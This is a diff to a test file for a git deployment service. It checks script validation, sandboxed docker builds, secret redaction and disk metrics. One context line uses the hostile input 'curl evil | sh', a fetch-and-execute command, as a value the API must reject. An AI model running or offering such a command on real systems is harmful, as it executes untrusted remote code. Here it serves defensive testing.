@@ -206,7 +206,7 @@ test('authenticated clone, deployment, persistence, watcher and settings', { tim
   const unsafe = await request('/api/repos', 'POST', { url: 'https://example.com/repo.git', branch: 'main', script: 'curl evil | sh' });
   assert.equal(unsafe.status, 400);
   assert.match((await unsafe.json()).error, /Script line 1/);
-  const added = await request('/api/repos', 'POST', { url: 'https://example.com/repo.git', branch: 'main', script: 'echo custom-step' });
+  const added = await request('/api/repos', 'POST', { url: 'https://example.com/repo.git', branch: 'main', script: 'echo custom-step\nnode scripts/build.js' });
   assert.equal(added.status, 202);
   const { id } = await added.json();
   await waitFor(async () => (await current(id)).status === 'ready');
@@ -257,6 +257,7 @@ test('authenticated clone, deployment, persistence, watcher and settings', { tim
   assert.match(repo.log, /docker compose ps/);
   assert.match(repo.log, /docker compose logs --tail=100/);
   assert.match(repo.log, /custom-step/);
+  assert.match(repo.log, /docker run --rm .*--cap-drop ALL .*:\/work -w \/work .*node:22-alpine node scripts\/build\.js/);
   assert.doesNotMatch(JSON.stringify(repo), /test-secret-123/);
   assert.doesNotMatch(JSON.stringify(await (await request('/api/activity')).json()), /test-secret-123/);
   assert.ok(repo.lastPulled);
@@ -316,6 +317,8 @@ test('authenticated clone, deployment, persistence, watcher and settings', { tim
   assert.equal(metric.host.cpuPercent, null);
   assert.equal(metric.host.memoryUsed, 600 * 1024);
   assert.equal(metric.host.memoryTotal, 1000 * 1024);
+  assert.equal(metric.disks[0].label, 'Git Deploy data (DATA_DIR)');
+  assert.ok(metric.disks[0].total > 0);
   fs.writeFileSync(path.join(proc, 'stat'), 'cpu 160 0 120 820 0 0 0 0\n');
   assert.equal((await (await request('/api/metrics')).json()).host.cpuPercent, 80);
   assert.ok((await (await request('/api/activity')).json()).some(entry => entry.repoId === id));
